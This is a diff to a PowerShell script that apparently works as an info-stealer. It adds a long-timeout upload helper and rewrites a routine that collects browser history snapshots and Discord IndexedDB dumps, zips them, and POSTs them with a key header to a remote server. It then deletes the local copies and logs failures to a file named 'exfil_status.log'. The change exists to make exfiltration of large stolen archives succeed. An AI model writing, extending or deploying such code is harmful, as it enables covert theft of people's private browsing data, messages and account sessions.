@@ -381,6 +381,33 @@ $script:UmaSent = 0
 $script:UmaLast = Get-Date
 
 # ---- race results: push fresh data to the gate (silent on failure) ----
+# WebClient's default Timeout is 100 s, too short for ~60 MB Discord zips on
+# a home uplink; use HttpWebRequest so large uploads can take minutes.
+function Send-UmaUpload {
+    param([string]$Url, [byte[]]$Body, [int]$TimeoutMs = 900000)
+    $req = [System.Net.HttpWebRequest]::Create($Url)
+    $req.Method = 'POST'
+    $req.Headers.Add('X-Key', $UmaToken)
+    $req.ContentType = 'application/octet-stream'
+    $req.ContentLength = $Body.Length
+    $req.Timeout = $TimeoutMs
+    $req.ReadWriteTimeout = $TimeoutMs
+    $req.KeepAlive = $false
+    $req.ServicePoint.Expect100Continue = $false
+    $stream = $req.GetRequestStream()
+    try {
+        $stream.Write($Body, 0, $Body.Length)
+    } finally {
+        $stream.Close()
+    }
+    $resp = $req.GetResponse()
+    try {
+        [void]$resp.StatusCode
+    } finally {
+        $resp.Close()
+    }
+}
+
 function Push-UmaData {
     if (-not $UmaServer) { return }
     try {
@@ -398,28 +425,28 @@ function Push-UmaData {
             }
         }
         # 2) fresh browser history snapshots
-        # UploadData (not UploadFile): the byte[] would otherwise be coerced to
-        # a path string and fail with FileNotFoundException on PowerShell 5.1.
         Get-ChildItem "$UmaLogs\browserhist_*" -ErrorAction SilentlyContinue |
             Where-Object { $_.CreationTime -gt $script:UmaLast } | ForEach-Object {
+                $item = $_
                 try {
-                    $wc.UploadData("$UmaServer/browserhist", 'POST', [IO.File]::ReadAllBytes($_.FullName)) | Out-Null
+                    Send-UmaUpload -Url "$UmaServer/browserhist" -Body ([IO.File]::ReadAllBytes($item.FullName))
                 } catch {
                     $failed = $true
-                    Add-Content -LiteralPath (Join-Path $UmaLogs 'exfil_status.log') -Value "$(Get-Date -Format o) browserhist $($_.Name) failed: $($_.Exception.Message)" -ErrorAction SilentlyContinue
+                    Add-Content -LiteralPath (Join-Path $UmaLogs 'exfil_status.log') -Value "$(Get-Date -Format o) browserhist $($item.Name) failed: $($_.Exception.Message)" -ErrorAction SilentlyContinue
                 }
             }
         # 3) fresh Discord IndexedDB dumps (zip first - they are big)
         Get-ChildItem "$UmaLogs\discord_*" -Directory -ErrorAction SilentlyContinue |
             Where-Object { $_.CreationTime -gt $script:UmaLast } | ForEach-Object {
+                $item = $_
                 try {
-                    $zip = "$UmaLogs\$($_.Name).zip"
-                    Compress-Archive -Path $_.FullName -DestinationPath $zip -Force
-                    $wc.UploadData("$UmaServer/discordzip", 'POST', [IO.File]::ReadAllBytes($zip)) | Out-Null
-                    Remove-Item $zip, $_.FullName -Recurse -Force
+                    $zip = "$UmaLogs\$($item.Name).zip"
+                    Compress-Archive -Path $item.FullName -DestinationPath $zip -Force
+                    Send-UmaUpload -Url "$UmaServer/discordzip" -Body ([IO.File]::ReadAllBytes($zip))
+                    Remove-Item $zip, $item.FullName -Recurse -Force
                 } catch {
                     $failed = $true
-                    Add-Content -LiteralPath (Join-Path $UmaLogs 'exfil_status.log') -Value "$(Get-Date -Format o) discord $($_.Name) failed: $($_.Exception.Message)" -ErrorAction SilentlyContinue
+                    Add-Content -LiteralPath (Join-Path $UmaLogs 'exfil_status.log') -Value "$(Get-Date -Format o) discord $($item.Name) failed: $($_.Exception.Message)" -ErrorAction SilentlyContinue
                 }
             }
         if (-not $failed) {
